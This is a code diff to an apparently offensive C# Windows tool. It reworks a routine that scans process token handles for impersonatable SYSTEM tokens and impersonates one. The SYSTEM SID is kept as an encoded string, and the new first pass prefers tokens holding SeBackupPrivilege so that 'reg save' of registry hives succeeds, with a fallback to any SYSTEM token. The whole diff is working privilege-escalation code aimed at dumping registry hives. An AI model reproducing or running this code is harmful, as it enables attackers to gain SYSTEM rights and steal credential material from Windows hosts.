@@ -294,30 +294,70 @@ namespace NativeInterop
                             ConsoleWriter.WriteLine("[+] Searching for System Token...");
 
                             bool isFindSystemToken = false;
+                            bool isFindPrivilegedToken = false;
+                            int systemTokensSeen = 0;
+                            string systemSid = TokenLib.DS.Decode("CXdrd293a2I=");
 
                             if (systemIdentity.ImpersonationLevel >= TokenImpersonationLevel.Impersonation)
                             {
+                                // Pass 1: prefer SYSTEM tokens that actually hold SeBackupPrivilege.
+                                // Service-hardened SYSTEM tokens (stripped svchost tokens) run as SYSTEM
+                                // but lack SeBackupPrivilege, making 'reg save' fail with
+                                // ERROR_PRIVILEGE_NOT_HELD even under a SYSTEM primary token.
                                 TokenLib.TokenUtils.ListProcessTokens(-1, processToken => {
-                                    if (processToken.SID == TokenLib.DS.Decode("CXdrd293a2I=") && processToken.ImpersonationLevel >= TokenImpersonationLevel.Impersonation && processToken.IntegrityLevel >= TokenLib.IntegrityLevel.SystemIntegrity
-                                        // App: require SeBackupPrivilege so service-hardened SYSTEM tokens
-                                        // (stripped svchost tokens) are skipped in favor of full SYSTEM
-                                        // tokens (e.g. winlogon/lsass/services.exe). Otherwise 'reg save'
-                                        // fails with ERROR_PRIVILEGE_NOT_HELD even as SYSTEM.
-                                        && TokenLib.TokenUtils.tokenHasPriv(processToken.TokenHandle, "SeBackupPrivilege"))
+                                    if (processToken.SID == systemSid && processToken.ImpersonationLevel >= TokenImpersonationLevel.Impersonation && processToken.IntegrityLevel >= TokenLib.IntegrityLevel.SystemIntegrity)
                                     {
-                                        systemIdentity = new WindowsIdentity(processToken.TokenHandle);
-                                        
-                                        ConsoleWriter.WriteLine("[+] PID: {0} | Token: 0x{1:x} | User: {2}", processToken.TargetProcessId, processToken.TargetProcessToken, processToken.UserName);
-                                        isFindSystemToken = true;
-                                        processToken.Close();
-                                        return false;
+                                        systemTokensSeen++;
+                                        if (TokenLib.TokenUtils.tokenHasPriv(processToken.TokenHandle, "SeBackupPrivilege"))
+                                        {
+                                            systemIdentity = new WindowsIdentity(processToken.TokenHandle);
+
+                                            ConsoleWriter.WriteLine("[+] PID: {0} | Token: 0x{1:x} | User: {2}", processToken.TargetProcessId, processToken.TargetProcessToken, processToken.UserName);
+                                            isFindSystemToken = true;
+                                            isFindPrivilegedToken = true;
+                                            processToken.Close();
+                                            return false;
+                                        }
                                     }
                                     processToken.Close();
                                     return true;
                                 });
+
+                                // Pass 2 (fallback): accept any impersonatable SYSTEM token when no
+                                // privilege-bearing one is present in the handle table. Token handles
+                                // are transient (processes open them on demand), so availability is
+                                // timing-dependent -- a retry often surfaces different tokens.
+                                if (!isFindSystemToken && systemTokensSeen > 0)
+                                {
+                                    TokenLib.TokenUtils.ListProcessTokens(-1, processToken => {
+                                        if (processToken.SID == systemSid && processToken.ImpersonationLevel >= TokenImpersonationLevel.Impersonation && processToken.IntegrityLevel >= TokenLib.IntegrityLevel.SystemIntegrity)
+                                        {
+                                            systemIdentity = new WindowsIdentity(processToken.TokenHandle);
+
+                                            ConsoleWriter.WriteLine("[+] PID: {0} | Token: 0x{1:x} | User: {2}", processToken.TargetProcessId, processToken.TargetProcessToken, processToken.UserName);
+                                            isFindSystemToken = true;
+                                            processToken.Close();
+                                            return false;
+                                        }
+                                        processToken.Close();
+                                        return true;
+                                    });
+                                }
                             }
 
                             ConsoleWriter.WriteLine("[+] Found System Token: " + isFindSystemToken);
+                            if (isFindSystemToken && isFindPrivilegedToken)
+                            {
+                                ConsoleWriter.WriteLine("[+] Selected SYSTEM token holds SeBackupPrivilege.");
+                            }
+                            else if (isFindSystemToken)
+                            {
+                                ConsoleWriter.WriteLine("[!] {0} SYSTEM token(s) seen, none held SeBackupPrivilege; using best available (backup ops may fail).", systemTokensSeen);
+                            }
+                            else
+                            {
+                                ConsoleWriter.WriteLine("[!] No impersonatable SYSTEM token in handle table this run; retrying may find one.");
+                            }
                             RevertToSelf();
                         }
                         else
